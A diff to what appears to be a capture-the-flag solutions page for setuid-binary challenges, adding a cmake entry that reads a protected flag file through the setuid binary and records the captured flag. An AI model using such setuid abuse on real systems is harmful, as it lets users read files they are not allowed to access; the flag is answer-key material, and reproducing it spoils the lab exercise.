@@ -14,6 +14,14 @@ ctf@babysuid_catdoc:~$ /babysuid_catdoc /flag
 ```
 </details>
 <details>
+  <summary><b>cmake</b></summary>
+
+```bash
+/babysuid_cmake -E time cat /flag
+# pwn_college{ddf55bef28b3d1ddaf643127e4eed6276d1239f1}
+```
+</details>
+<details>
   <summary><b>yasm</b></summary>
 
 ```bash
